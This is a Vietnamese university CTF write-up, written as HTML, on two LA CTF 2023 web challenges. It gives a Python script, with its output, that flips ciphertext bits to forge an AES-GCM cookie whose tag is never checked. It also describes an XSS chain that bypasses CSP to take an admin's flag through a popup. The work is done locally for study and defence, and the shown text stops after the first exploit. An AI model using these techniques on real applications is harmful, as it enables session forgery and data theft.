@@ -1,0 +1,550 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+<meta charset="UTF-8">
+<title>Báo cáo đồ án thực hành CTF - UET.CN3124</title>
+<style>
+  * { box-sizing: border-box; }
+  html, body { margin: 0; padding: 0; }
+  body {
+    font-family: Arial, "Segoe UI", sans-serif;
+    font-size: 9.8pt;
+    line-height: 1.36;
+    color: #14202b;
+  }
+  p { margin: 0 0 5px 0; text-align: justify; }
+  ul, ol { margin: 2px 0 6px 0; padding-left: 18px; }
+  li { margin-bottom: 2px; text-align: justify; }
+  h1, h2, h3 { color: #0b2e59; margin: 0; line-height: 1.25; }
+  h1.sec { font-size: 14.5pt; margin: 12px 0 6px 0; padding-bottom: 3px; border-bottom: 1.5px solid #0b2e59; page-break-after: avoid; }
+  h2.sub { font-size: 11.4pt; margin: 10px 0 4px 0; page-break-after: avoid; }
+  h3.subsub { font-size: 10.2pt; margin: 7px 0 3px 0; color: #123b6d; page-break-after: avoid; }
+  code { font-family: Consolas, "Courier New", monospace; font-size: 8.7pt; background: #eef2f7; padding: 0 2px; border-radius: 2px; }
+  pre {
+    font-family: Consolas, "Courier New", monospace;
+    font-size: 7.9pt;
+    line-height: 1.28;
+    background: #f4f7fa;
+    border: 1px solid #cfd9e3;
+    border-left: 3px solid #2d5d8f;
+    padding: 6px 8px;
+    margin: 4px 0 7px 0;
+    white-space: pre-wrap;
+    word-break: break-word;
+    page-break-inside: avoid;
+  }
+  .small { font-size: 8.4pt; color: #495a6b; }
+  .caption { font-size: 8.3pt; color: #33475b; text-align: center; margin: 1px 0 8px 0; font-style: italic; }
+  .callout { background: #eef5fb; border: 1px solid #b8d0e6; padding: 6px 9px; margin: 5px 0 8px 0; font-size: 9.2pt; page-break-inside: avoid; }
+  .warn { background: #fff6e8; border-color: #e7c48d; }
+  table { width: 100%; border-collapse: collapse; margin: 4px 0 7px 0; font-size: 8.5pt; page-break-inside: avoid; }
+  th, td { border: 1px solid #b9c6d3; padding: 3px 5px; vertical-align: top; text-align: left; }
+  th { background: #e4edf6; color: #0b2e59; font-weight: bold; }
+  tr:nth-child(even) td { background: #fafcfe; }
+  figure { margin: 5px 0 7px 0; page-break-inside: avoid; text-align: center; }
+  figure img { max-width: 100%; border: 1px solid #9fb3c8; }
+  .fig-row { display: flex; gap: 8px; justify-content: center; align-items: flex-start; }
+  .fig-row figure { flex: 1; margin: 2px 0 4px 0; }
+  .fig-row img { width: 100%; }
+  .shot-crop { overflow: hidden; border: 1px solid #9fb3c8; margin: 0 auto; background: #fff; }
+  .shot-crop img { display: block; width: 100%; height: auto; border: none; }
+  .page-break { page-break-before: always; break-before: page; }
+  .keep { page-break-inside: avoid; }
+
+  /* Cover */
+  .cover { height: 252mm; display: flex; flex-direction: column; align-items: center; text-align: center; page-break-after: always; }
+  .cover .uni { margin-top: 14mm; font-size: 12pt; font-weight: bold; letter-spacing: 0.4px; line-height: 1.5; }
+  .cover .rule { width: 48mm; height: 2px; background: #0b2e59; margin: 6mm auto 9mm auto; }
+  .cover .kind { font-size: 16pt; font-weight: bold; color: #0b2e59; letter-spacing: 0.6px; }
+  .cover .course { margin-top: 4mm; font-size: 11.5pt; }
+  .cover .title { margin: 13mm 5mm 0 5mm; font-size: 16pt; line-height: 1.4; color: #0b2e59; font-weight: bold; }
+  .cover .topic { margin-top: 6mm; font-size: 12pt; font-style: italic; }
+  .cover .cover-info { width: 120mm; margin: 16mm auto 0 auto; font-size: 10.8pt; border: none; }
+  .cover .cover-info td { border: none; padding: 3px 6px; background: transparent !important; }
+  .cover .cover-info td:first-child { text-align: right; font-weight: bold; width: 42mm; }
+  .cover .cover-info td:last-child { text-align: left; }
+  .cover .cover-foot { margin-top: auto; margin-bottom: 4mm; font-size: 10.5pt; }
+
+  /* Info page */
+  .info-table td:first-child { width: 34%; font-weight: bold; background: #f1f6fb; }
+  .toc { margin-top: 8px; font-size: 9.4pt; }
+  .toc-item { display: flex; align-items: baseline; margin: 2px 0; }
+  .toc-item .t { white-space: nowrap; }
+  .toc-item .dots { flex: 1; border-bottom: 1px dotted #8aa0b6; margin: 0 4px; transform: translateY(-3px); }
+  .toc-sub { margin-left: 16px; color: #33475b; }
+  .refs p { padding-left: 22px; text-indent: -22px; margin-bottom: 4px; font-size: 8.7pt; }
+  .appx pre { max-height: none; }
+  .sig { margin-top: 8mm; font-size: 9pt; color: #33475b; }
+  img.shot { max-height: 78mm; width: auto; }
+</style>
+</head>
+<body>
+
+<!-- ================= COVER ================= -->
+<section class="cover">
+  <div class="uni">ĐẠI HỌC QUỐC GIA HÀ NỘI<br>TRƯỜNG ĐẠI HỌC CÔNG NGHỆ</div>
+  <div class="rule"></div>
+  <div class="kind">BÁO CÁO ĐỒ ÁN THỰC HÀNH CTF JEOPARDY</div>
+  <div class="course">Học phần: UET.CN3124 – An toàn và an ninh mạng</div>
+  <div class="title">Khai thác ứng dụng Web qua hai challenge LA CTF 2023:<br>zero-trust và california-state-police</div>
+  <div class="topic">Chủ đề: Khai thác ứng dụng Web (Web Security)</div>
+  <table class="cover-info">
+    <tr><td>Họ và tên sinh viên:</td><td>[Điền họ và tên]</td></tr>
+    <tr><td>Mã số sinh viên:</td><td>[Điền MSSV]</td></tr>
+    <tr><td>Ngày nộp:</td><td>22/12/2026</td></tr>
+    <tr><td>Hạn nộp:</td><td>Theo thông báo trên Canvas/LMS (dự kiến tuần 14)</td></tr>
+  </table>
+  <div class="cover-foot">Hà Nội – 2026</div>
+</section>
+
+<!-- ================= INFO + TOC ================= -->
+<section>
+  <h1 class="sec" style="margin-top:0;">Thông tin đồ án và mục lục</h1>
+  <table class="info-table">
+    <tr><td>Mã học phần</td><td>UET.CN3124</td></tr>
+    <tr><td>Tên học phần</td><td>An toàn và an ninh mạng</td></tr>
+    <tr><td>Tên đồ án</td><td>Dự án thực hành CTF Jeopardy – Khai thác ứng dụng Web: zero-trust và california-state-police (LA CTF 2023)</td></tr>
+    <tr><td>Chủ đề CTF</td><td>Khai thác ứng dụng Web (Web Security)</td></tr>
+    <tr><td>Hình thức</td><td>Bài tập cá nhân – 30% điểm tổng kết học phần</td></tr>
+    <tr><td>Họ và tên sinh viên</td><td>[Điền họ và tên]</td></tr>
+    <tr><td>Mã số sinh viên</td><td>[Điền MSSV]</td></tr>
+    <tr><td>Ngày nộp</td><td>22/12/2026</td></tr>
+    <tr><td>Hạn nộp</td><td>Theo thông báo trên Canvas/LMS (dự kiến tuần 14)</td></tr>
+  </table>
+
+  <div class="toc">
+    <div class="toc-item"><span class="t">1. Tóm tắt</span><span class="dots"></span><span class="toc-page" data-target="sec-1">3</span></div>
+    <div class="toc-item"><span class="t">2. Giới thiệu đề tài và mục tiêu</span><span class="dots"></span><span class="toc-page" data-target="sec-2">3</span></div>
+    <div class="toc-item"><span class="t">3. Bối cảnh challenge và kiến thức nền liên quan</span><span class="dots"></span><span class="toc-page" data-target="sec-3">3</span></div>
+    <div class="toc-item toc-sub"><span class="t">3.1. Challenge zero-trust</span><span class="dots"></span><span class="toc-page" data-target="sec-3-1">3</span></div>
+    <div class="toc-item toc-sub"><span class="t">3.2. Challenge california-state-police</span><span class="dots"></span><span class="toc-page" data-target="sec-3-2">4</span></div>
+    <div class="toc-item"><span class="t">4. Môi trường thực nghiệm và công cụ sử dụng</span><span class="dots"></span><span class="toc-page" data-target="sec-4">4</span></div>
+    <div class="toc-item"><span class="t">5. Quy trình thực hiện từng bước</span><span class="dots"></span><span class="toc-page" data-target="sec-5">5</span></div>
+    <div class="toc-item toc-sub"><span class="t">5.1. Tái hiện môi trường bằng Docker</span><span class="dots"></span><span class="toc-page" data-target="sec-5-1">5</span></div>
+    <div class="toc-item toc-sub"><span class="t">5.2. Khai thác zero-trust</span><span class="dots"></span><span class="toc-page" data-target="sec-5-2">5</span></div>
+    <div class="toc-item toc-sub"><span class="t">5.3. Khai thác california-state-police</span><span class="dots"></span><span class="toc-page" data-target="sec-5-3">6</span></div>
+    <div class="toc-item"><span class="t">6. Kết quả thu được</span><span class="dots"></span><span class="toc-page" data-target="sec-6">7</span></div>
+    <div class="toc-item"><span class="t">7. Phân tích kỹ thuật và phân tích phòng thủ</span><span class="dots"></span><span class="toc-page" data-target="sec-7">8</span></div>
+    <div class="toc-item"><span class="t">8. Phần tùy biến hoặc mở rộng của sinh viên</span><span class="dots"></span><span class="toc-page" data-target="sec-8">9</span></div>
+    <div class="toc-item"><span class="t">9. Đánh giá, hạn chế và bài học rút ra</span><span class="dots"></span><span class="toc-page" data-target="sec-9">10</span></div>
+    <div class="toc-item"><span class="t">10. Kết luận</span><span class="dots"></span><span class="toc-page" data-target="sec-10">10</span></div>
+    <div class="toc-item"><span class="t">11. Tài liệu tham khảo</span><span class="dots"></span><span class="toc-page" data-target="sec-11">11</span></div>
+    <div class="toc-item"><span class="t">12. Phụ lục</span><span class="dots"></span><span class="toc-page" data-target="sec-12">12</span></div>
+  </div>
+
+  <div class="callout" style="margin-top:10px;">
+    <b>Ghi chú về phạm vi và đạo đức:</b> toàn bộ thực nghiệm được thực hiện trên bản sao cục bộ của hai challenge mã nguồn mở LA CTF 2023, chỉ lắng nghe trên <code>127.0.0.1</code>. Báo cáo không thực hiện bất kỳ quét, khai thác hay thu thập dữ liệu nào trên hệ thống thật. Hai flag được công bố công khai trong kho <i>lactf-archive</i> và được dùng làm mục tiêu kiểm chứng trong môi trường Docker tái hiện.
+  </div>
+</section>
+
+<!-- ================= MAIN CONTENT ================= -->
+<section id="sec-1" class="page-break">
+  <h1 class="sec" style="margin-top:0;">1. Tóm tắt</h1>
+  <p>Báo cáo trình bày quá trình phân tích mã nguồn, tái hiện cục bộ, khai thác và phòng thủ hai challenge Web của LA CTF 2023 thuộc chủ đề <b>Web Security</b>: <code>zero-trust</code> và <code>california-state-police</code> [1], [2]. Với <code>zero-trust</code>, ứng dụng dùng AES-256-GCM để mã hóa cookie xác thực nhưng chỉ gọi <code>cipher.update()</code> mà không gọi <code>cipher.final()</code>; thẻ xác thực GCM do đó không bao giờ được kiểm tra. Em lợi dụng tính khả biến của chế độ CTR để sửa bit trong ciphertext, thay trường <code>tmpfile</code> từ đường dẫn paste tạm sang <code>/flag.txt</code> và đọc được flag. Với <code>california-state-police</code>, ứng dụng lưu trữ XSS và đăng ký middleware CSP <i>sau</i> các route <code>/flag</code>, khiến phản hồi <code>/flag</code> không có CSP. Inline script trên trang report mở một popup tới <code>/flag</code> (không bị chặn vì là điều hướng), dùng <code>document.write()</code> tạo tài liệu thứ hai không có CSP, gửi <code>POST /flag</code> same-origin kèm cookie admin và exfiltrate flag ra máy chủ thu thập cục bộ.</p>
+  <p>Hai challenge được build lại nguyên bản bằng Docker trên nền <code>node:19-bullseye-slim</code>, khai thác bằng script Python tự viết, ghi nhận bằng chứng tự động bằng proxy HTTP ghi log, admin bot mô phỏng, collector cục bộ, ảnh chụp màn hình và log. Em cũng xây dựng các biến thể bản vá để kiểm chứng phòng thủ: gọi <code>cipher.final()</code> cho <code>zero-trust</code>; đưa CSP lên trước route, escape dữ liệu report và loại bỏ <code>unsafe-inline</code> cho <code>california-state-police</code>. Kết quả thu được là hai flag <code>lactf{m4yb3_st1ck_t0_l1br4r1es_wr1tt3n_by_comp3t3nt_p3opl3}</code> và <code>lactf{m4yb3_g1v1ng_fr33_xss_1s_jus7_4_b4d_1d3a}</code>. Các thí nghiệm đối chứng cho thấy bản vá chặn được khai thác, đồng thời minh họa rõ nguyên lý “kiểm tra toàn vẹn trước khi tin dữ liệu” và “phòng thủ nhiều lớp cho ứng dụng web”.</p>
+</section>
+
+<section id="sec-2">
+  <h1 class="sec">2. Giới thiệu đề tài và mục tiêu</h1>
+  <p>Theo hướng dẫn đồ án thực hành CTF Jeopardy của học phần UET.CN3124 [5], sinh viên chọn một chủ đề chính và một cụm challenge nhất quán để đi sâu phân tích, đồng thời phải chứng minh được <i>vì sao</i> lời giải hoạt động chứ không chỉ tìm ra flag. Trong các nhóm chủ đề được gợi ý, em chọn <b>Khai thác ứng dụng Web (Web Security)</b> vì kiến thức về xác thực, session/token, XSS và CSP liên hệ trực tiếp với nội dung an toàn ứng dụng web của môn học, đồng thời có thể tái hiện hoàn toàn cục bộ bằng mã nguồn công khai.</p>
+  <p>Hai challenge được chọn nằm trong kho lưu trữ LA CTF 2023 [1], [2], sự kiện được CTFtime ghi nhận tại [4]:</p>
+  <ul>
+    <li><b>zero-trust</b> (tác giả aplet123): một ứng dụng pastebin nhỏ viết bằng Express, tự cuộn cơ chế token bằng AES-256-GCM thay vì dùng thư viện JWT. Challenge buộc người giải nhìn vào cách thư viện crypto được gọi và bản chất của authenticated encryption.</li>
+    <li><b>california-state-police</b> (tác giả aplet123): một ứng dụng nhận “báo án” (report) và có admin bot ghé thăm, với CSP được quảng bá là “tính năng bảo mật mới nhất”. Challenge kết hợp stored XSS, chính sách CSP, thứ tự middleware trong Express và hành vi của trình duyệt (popup, <code>document.write</code>, same-origin cookie).</li>
+  </ul>
+  <p><b>Lý do chọn cặp challenge:</b> hai bài bổ trợ nhau thành một cụm nhiệm vụ thống nhất. <code>zero-trust</code> là lỗi phía máy chủ liên quan đến toàn vẹn/xác thực dữ liệu do client gửi lên (cookie mã hóa), còn <code>california-state-police</code> là lỗi phía trình duyệt/nội dung (XSS, CSP, cookie của admin). Nếu chỉ giải một bài, phạm vi phân tích sẽ hẹp; còn nếu chọn một bài crypto và một bài web thì sẽ phá vỡ yêu cầu “một chủ đề chính”. Cả hai bài đều có source code đầy đủ, Dockerfile, mô tả rõ ràng và flag công khai trong archive nên phù hợp để tái hiện, kiểm chứng và mở rộng phòng thủ.</p>
+  <p><b>Mục tiêu của đồ án:</b></p>
+  <ol>
+    <li>Phân tích source code, xác định nguyên nhân gốc rễ (root cause) và điều kiện thành công của từng lỗ hổng.</li>
+    <li>Thiết lập môi trường Docker sạch, tái hiện challenge nguyên bản và tự viết công cụ khai thác có tham số, có kiểm tra dữ liệu và ghi bằng chứng.</li>
+    <li>Chứng minh kết quả bằng flag, log trung gian, proxy request-level và ảnh chụp màn hình từng bước.</li>
+    <li>Đề xuất và kiểm chứng bản vá ở cả góc nhìn tấn công và phòng thủ; so sánh phương án thay thế.</li>
+    <li>Rút ra bài học về bảo mật mã hóa ứng dụng, CSP, XSS, thứ tự middleware, quy trình ghi bằng chứng và đạo đức thực nghiệm.</li>
+  </ol>
+</section>
+
+<section id="sec-3">
+  <h1 class="sec">3. Bối cảnh challenge và kiến thức nền liên quan</h1>
+
+  <h2 class="sub" id="sec-3-1">3.1. Challenge zero-trust</h2>
+  <p><b>Mô tả:</b> challenge mô tả tác giả “không còn tin tưởng thư viện JWT nên tự roll một cơ chế xác thực”, nhắc tới “zero trust proofs in cryptography” và ghi rõ flag nằm ở <code>/flag.txt</code> [1]. Source code là một ứng dụng Express ~80 dòng: mỗi lần trình duyệt chưa có cookie hợp lệ, server tạo một file paste tạm ngẫu nhiên trong <code>/tmp/pastestore/&lt;32 ký tự hex&gt;</code>, đóng gói đường dẫn file thành JSON, mã hóa bằng AES-256-GCM với khóa 32 byte sinh ngẫu nhiên lúc khởi động, rồi lưu <code>iv</code>, <code>authTag</code>, <code>ciphertext</code> dưới dạng ba đoạn base64 nối bằng dấu chấm trong cookie <code>auth</code>. Route <code>GET /</code> đọc file tại <code>tmpfile</code> và chèn nội dung vào <code>&lt;textarea&gt;</code>; route <code>POST /update</code> ghi nội dung người dùng vào file đó.</p>
+  <p><b>Kiến thức nền – AES-GCM:</b> AES-GCM là chế độ mã hóa có xác thực (AEAD) kết hợp CTR để bảo mật và GHASH để tạo thẻ xác thực 16 byte [7]. Về lý thuyết, khi giải mã phải kiểm tra thẻ trước khi chấp nhận plaintext. Tuy nhiên API của Node.js tách quá trình này thành hai bước: <code>decipher.update(ct)</code> thực hiện giải mã CTR và trả về plaintext ngay, còn <code>decipher.final()</code> mới hoàn tất và ném lỗi nếu thẻ GCM không hợp lệ [6]. Đoạn code của challenge gọi <code>cipher.setAuthTag(authTag)</code>, <code>cipher.update(ct)</code>, rồi <code>JSON.parse(...)</code> nhưng <b>không gọi <code>cipher.final()</code></b>; vì vậy thẻ xác thực thực tế bị bỏ qua và ciphertext trở thành một bản mã CTR có thể bị sửa bit có chủ đích.</p>
+  <p><b>Kiến thức nền – tính khả biến CTR:</b> với <code>C = P ⊕ KS</code>, nếu attacker biết/đoán một phần plaintext <code>P</code> và muốn đổi thành <code>P'</code> thì chỉ cần gửi <code>C' = C ⊕ P ⊕ P'</code>; khi server giải mã sẽ nhận <code>P'</code> mà không cần khóa. Ở đây plaintext là JSON có độ dài cố định 62 byte: <code>{"tmpfile":"/tmp/pastestore/&lt;32 hex&gt;"}</code>. Phần đầu 28 byte đã biết chính xác, 32 ký tự hex ngẫu nhiên và <code>"}</code> phía sau không cần biết nếu ta không thay đổi chúng. Ý tưởng là biến 28 byte đầu thành <code>{"tmpfile":"/flag.txt","k":"</code> (cũng 28 byte) để 32 ký tự hex ngẫu nhiên trở thành giá trị của khóa <code>"k"</code>, tạo ra JSON hợp lệ trỏ <code>tmpfile</code> tới <code>/flag.txt</code>.</p>
+  <table>
+    <tr><th>Thành phần</th><th>Kích thước</th><th>Vai trò</th></tr>
+    <tr><td><code>iv</code></td><td>16 byte (base64 24 ký tự có đệm)</td><td>Nonce của AES-GCM, sinh ngẫu nhiên mỗi lần tạo cookie</td></tr>
+    <tr><td><code>authTag</code></td><td>16 byte (base64 24 ký tự có đệm)</td><td>Thẻ xác thực GHASH; bị server bỏ qua do thiếu <code>final()</code></td></tr>
+    <tr><td><code>ciphertext</code></td><td>62 byte (base64 84 ký tự có đệm)</td><td>Mã hóa JSON chứa <code>tmpfile</code>; có thể sửa bit theo kiểu CTR</td></tr>
+  </table>
+  <div class="caption">Bảng 1. Cấu trúc cookie <code>auth</code> của zero-trust (đối chiếu từ source [1] và log thực nghiệm).</div>
+
+  <h2 class="sub" id="sec-3-2">3.2. Challenge california-state-police</h2>
+  <p><b>Mô tả:</b> challenge có giao diện “California State Police” với lời giới thiệu mỉa mai rằng site đã “nâng cấp lên các tính năng bảo mật mới nhất” nhưng không dùng được CSS [2]. Ứng dụng cung cấp form gửi <code>POST /report</code> với trường <code>crime</code> (tối đa 2048 ký tự), lưu vào <code>Map</code> theo UUID và chuyển hướng tới <code>GET /report/:id</code>; nội dung report được trả về nguyên văn với <code>Content-Type: text/html</code>. Endpoint <code>GET /flag</code> trả 400, còn <code>POST /flag</code> trả flag nếu cookie <code>adminpw</code> trùng giá trị bí mật. Admin bot [3] mở trình duyệt, đặt cookie <code>adminpw</code> (HttpOnly, SameSite=Lax theo mô tả challenge), truy cập URL do người chơi gửi, chờ mạng rảnh tối đa 5 giây rồi đóng tab. Mục tiêu là lấy flag từ admin bot.</p>
+  <p><b>Kiến thức nền – CSP và thứ tự middleware:</b> Content Security Policy (CSP) là header cho phép server khai báo nguồn tài nguyên được phép tải/exec trong tài liệu [8]. Challenge đặt <code>Content-Security-Policy: default-src 'none'; script-src 'unsafe-inline'</code>. <code>script-src 'unsafe-inline'</code> cho phép script inline (nên stored XSS vẫn thực thi), nhưng <code>default-src 'none'</code> làm <code>connect-src</code>, <code>img-src</code>, <code>frame-src</code>… đều bị chặn. Điểm mấu chốt nằm ở thứ tự đăng ký middleware trong Express [12]: các route <code>GET/POST /flag</code> được khai báo <b>trước</b> <code>app.use((req,res,next)=&gt;res.set("Content-Security-Policy", ...))</code>. Khi request tới <code>/flag</code>, route xử lý và gửi phản hồi, middleware CSP phía sau không bao giờ chạy, nên <code>/flag</code> không có CSP. Ngược lại <code>/report</code> và <code>/report/:id</code> được khai báo sau middleware nên có đầy đủ CSP.</p>
+  <p><b>Kiến thức nền – hành vi trình duyệt:</b> CSP kiểm soát việc tải tài nguyên trong một tài liệu nhưng không chặn điều hướng người dùng mở cửa sổ mới bằng <code>window.open()</code> [9]. Mỗi tài liệu có chính sách CSP riêng lấy từ response tạo ra nó; khi mở popup tới <code>/flag</code> (không có CSP), tài liệu popup không bị ràng buộc bởi CSP của trang mở đầu. Lời gọi <code>document.write()</code> từ trang mở đầu ghi đè nội dung popup nhưng vẫn thuộc tài liệu popup đó, nên script và request mạng trong nội dung mới được phép. Cookie <code>adminpw</code> có HttpOnly nên JavaScript không đọc được qua <code>document.cookie</code>, nhưng trình duyệt vẫn tự động gửi cookie đó trong request same-origin <code>fetch('/flag', {method:'POST'})</code>; thuộc tính SameSite=Lax không cản trở request same-origin/cùng site [13]. Đây là điểm khác biệt quan trọng giữa “bảo vệ cookie khỏi bị đọc” và “bảo vệ cookie khỏi bị dùng bởi XSS”.</p>
+</section>
+
+<section id="sec-4">
+  <h1 class="sec">4. Môi trường thực nghiệm và công cụ sử dụng</h1>
+  <p>Toàn bộ thí nghiệm chạy trên một máy cá nhân Windows 11, sử dụng Docker Desktop ở chế độ Linux container để giữ nguyên đường dẫn tuyệt đối <code>/tmp/pastestore</code> và <code>/flag.txt</code> như môi trường gốc. Bảng 2 tóm tắt các thành phần chính; phiên bản chi tiết được lưu tại <code>workspace/evidence/logs/environment.txt</code>.</p>
+  <table>
+    <tr><th>Thành phần</th><th>Phiên bản / cấu hình</th><th>Vai trò trong thực nghiệm</th></tr>
+    <tr><td>Hệ điều hành</td><td>Windows 11 Home 10.0.26300</td><td>Máy thực hiện, chạy Docker, Chrome, script Python/Node</td></tr>
+    <tr><td>Docker Engine</td><td>28.3.0, server 28.3.0 linux</td><td>Build và chạy container từ Dockerfile gốc của challenge</td></tr>
+    <tr><td>Image nền</td><td><code>node:19-bullseye-slim</code></td><td>Môi trường giống ban tổ chức (theo Dockerfile [1], [2])</td></tr>
+    <tr><td>Python</td><td>3.12.9, <code>requests</code> 2.32.3</td><td>Viết script khai thác, kiểm tra header, điều phối bot/collector</td></tr>
+    <tr><td>Node.js / Chrome</td><td>Node v22.14.0; Google Chrome 159.0.8154.108 (headless)</td><td>Chạy collector, proxy, admin bot mô phỏng và xuất PDF báo cáo</td></tr>
+    <tr><td>Thư viện Node</td><td><code>puppeteer-core</code> 24, <code>express</code> 5</td><td>Điều khiển Chrome, dựng admin bot và máy chủ thu thập cục bộ</td></tr>
+    <tr><td>Công cụ khác</td><td>curl, PyMuPDF, Git</td><td>Kiểm tra header, đếm trang PDF, tải mã nguồn</td></tr>
+  </table>
+  <div class="caption">Bảng 2. Môi trường thực nghiệm và công cụ.</div>
+  <p><b>Bố trí cổng và container:</b></p>
+  <table>
+    <tr><th>Cổng (127.0.0.1)</th><th>Tên / container</th><th>Mục đích</th></tr>
+    <tr><td>8080</td><td><code>lactf-zero-trust</code></td><td>zero-trust nguyên bản (lỗ hổng thiếu <code>final()</code>)</td></tr>
+    <tr><td>8081</td><td><code>lactf-csp</code></td><td>california-state-police nguyên bản (CSP đặt sau route <code>/flag</code>)</td></tr>
+    <tr><td>8082</td><td><code>lactf-zero-trust-fixed</code></td><td>Bản vá zero-trust: gọi <code>cipher.final()</code>, log cookie không hợp lệ</td></tr>
+    <tr><td>8083 / 8084 / 8085</td><td><code>lactf-csp-csp</code>, <code>-escape</code>, <code>-both</code></td><td>Ba chế độ bản vá CSP: chỉ đưa CSP lên trước; chỉ escape report; kết hợp cả hai và bỏ <code>unsafe-inline</code></td></tr>
+    <tr><td>8086 / 8087</td><td><code>http-log-proxy.js</code></td><td>Proxy ghi log request/response cho challenge gốc và bản vá CSP</td></tr>
+    <tr><td>9090</td><td><code>collector.js</code></td><td>Máy chủ thu thập cục bộ thay cho webhook.site, lưu query exfiltrate</td></tr>
+    <tr><td>9091</td><td><code>admin-bot.js</code></td><td>Admin bot mô phỏng: đặt cookie HttpOnly, mở URL, ghi log trang/popup</td></tr>
+  </table>
+  <div class="caption">Bảng 3. Bố trí các cổng và dịch vụ cục bộ.</div>
+  <p><b>Cấu trúc thư mục làm việc:</b> <code>challenges/</code> chứa mã nguồn tải từ <i>lactf-archive</i>; <code>workspace/scripts/</code> chứa script khai thác và kiểm tra; <code>workspace/local-servers/</code> chứa collector, proxy và các biến thể bản vá; <code>workspace/bot/</code> chứa admin bot mô phỏng và script chụp ảnh; <code>workspace/evidence/</code> chứa log, ảnh chụp và HTML kết quả; <code>workspace/report/</code> chứa nguồn báo cáo. Mã nguồn challenge gốc không bị sửa; các bản vá được mount thành file riêng khi chạy container.</p>
+</section>
+
+<section id="sec-5">
+  <h1 class="sec">5. Quy trình thực hiện từng bước</h1>
+
+  <h2 class="sub" id="sec-5-1">5.1. Tái hiện môi trường bằng Docker</h2>
+  <p>Em tải mã nguồn hai challenge từ kho <i>lactf-archive</i> (bao gồm <code>Dockerfile</code>, <code>package.json</code>, <code>package-lock.json</code>, source và các file tĩnh), sau đó build và chạy container với cổng chỉ bind trên loopback:</p>
+  <pre>docker build -t lactf-zero-trust:local challenges/web/zero-trust
+docker run -d --name lactf-zero-trust -p 127.0.0.1:8080:8080 -e PORT=8080 lactf-zero-trust:local
+
+docker build -t lactf-csp:local challenges/web/california-state-police
+docker run -d --name lactf-csp -p 127.0.0.1:8081:8080 -e PORT=8080 \
+  -e "FLAG=lactf{m4yb3_g1v1ng_fr33_xss_1s_jus7_4_b4d_1d3a}" \
+  -e ADMINPW=9b4b8557bda4e9a8847300e052a9c1d3 lactf-csp:local</pre>
+  <p>Hai container khởi động bình thường; <code>curl -i http://127.0.0.1:8080/</code> trả về <code>Set-Cookie: auth=...</code> gồm ba đoạn base64 ngăn bởi dấu chấm, còn <code>curl -i http://127.0.0.1:8081/flag</code> trả 400 và <b>không có</b> header CSP. Đây là quan sát đầu tiên xác nhận môi trường tái hiện đúng hành vi của source code.</p>
+
+  <h2 class="sub" id="sec-5-2">5.2. Khai thác zero-trust</h2>
+  <p><b>Bước 1 – Đọc source, xác định lỗi:</b> đoạn xử lý cookie trong <code>needsAuth()</code> [1] có dạng:</p>
+  <pre>const [iv, authTag, ct] = auth.split(".").map((x) =&gt; Buffer.from(x, "base64"));
+const cipher = crypto.createDecipheriv("aes-256-gcm", key, iv);
+cipher.setAuthTag(authTag);
+res.locals.user = JSON.parse(cipher.update(ct).toString("utf8"));
+// KHÔNG có cipher.final() -&gt; thẻ GCM chưa bao giờ được kiểm tra</pre>
+  <p><b>Bước 2 – Quan sát cookie:</b> gửi <code>GET /</code> lần đầu, server gọi <code>makeAuth()</code> và trả cookie hợp lệ. Script <code>check_headers.py</code> giải mã các đoạn base64 và xác nhận <code>iv</code> 16 byte, <code>authTag</code> 16 byte, <code>ciphertext</code> 62 byte. Vì plaintext do server tạo luôn có cấu trúc cố định, ta biết chính xác 28 byte đầu <code>{"tmpfile":"/tmp/pastestore/</code>; 34 byte còn lại gồm 32 ký tự hex ngẫu nhiên và <code>"}</code>.</p>
+  <p><b>Bước 3 – Thiết kế plaintext đích:</b> cần một chuỗi JSON đúng 62 byte, có 28 byte đầu khác đi theo hướng mong muốn và 28 byte cuối vẫn bắt đầu bằng dấu mở chuỗi để 32 ký tự hex ngẫu nhiên trở thành giá trị hợp lệ. Chọn khóa bổ sung <code>"k"</code> (hoặc <code>"x"</code>) sao cho <code>{"tmpfile":"/flag.txt","k":"</code> dài đúng 28 byte. Tổng quát, nếu đường dẫn đích dài <i>p</i> byte thì khóa phụ dài <i>k</i> phải thỏa <code>12 + p + 6 + k = 28</code>, tức <code>p + k = 10</code>; <code>/flag.txt</code> dài 9 byte nên cần khóa 1 ký tự.</p>
+  <pre>cur = b'{"tmpfile":"/tmp/pastestore/' + b'a'*32 + b'"}'   # 62 byte, chỉ 28 byte đầu được dùng
+des = b'{"tmpfile":"/flag.txt","k":"' + b'a'*32 + b'"}' # 62 byte
+forged_ct = bytes(c ^ p ^ d for c, p, d in zip(ct, cur, des))
+forged_cookie = b64(iv) + "." + b64(tag) + "." + b64(forged_ct)   # giữ nguyên iv và tag</pre>
+  <p><b>Bước 4 – Gửi cookie giả mạo:</b> script <code>solve_zero_trust.py</code> (tự viết) thực hiện: lấy cookie hợp lệ → tách 3 phần → tính diff → gửi request thứ hai với cookie đã sửa → trích nội dung <code>&lt;textarea&gt;</code>. Kết quả thực tế: 14 byte ciphertext tại offset 13–27 bị đổi; <code>iv</code> và <code>authTag</code> giữ nguyên; server trả HTTP 200 và textarea chứa flag. Output rút gọn:</p>
+  <pre>[*] iv=16 bytes, tag=16 bytes, ct=62 bytes
+[*] Known plaintext    : {"tmpfile":"/tmp/pastestore/&lt;32 hex&gt;"}
+[*] Desired plaintext  : {"tmpfile":"/flag.txt","k":"&lt;32 hex&gt;"}
+[*] Ciphertext bytes changed: 14 (offsets 13..27)
+[*] Server response textarea content:
+    lactf{m4yb3_st1ck_t0_l1br4r1es_wr1tt3n_by_comp3t3nt_p3opl3}
+[+] FLAG: lactf{m4yb3_st1ck_t0_l1br4r1es_wr1tt3n_by_comp3t3nt_p3opl3}</pre>
+  <figure>
+    <div class="shot-crop" style="width:64%; height:31mm;"><img src="../evidence/screenshots/zt-01-initial.png"></div>
+    <div class="caption">Hình 1. Trang zero-trust sau lần truy cập đầu tiên: server cấp cookie mới và textarea chứa nội dung mặc định.</div>
+  </figure>
+  <figure>
+    <div class="shot-crop" style="width:64%; height:31mm;"><img src="../evidence/screenshots/zt-02-exploited-flag.png"></div>
+    <div class="caption">Hình 2. Cùng trang zero-trust sau khi gửi cookie giả mạo: trường <code>tmpfile</code> đã trỏ tới <code>/flag.txt</code> và flag được hiển thị trong textarea.</div>
+  </figure>
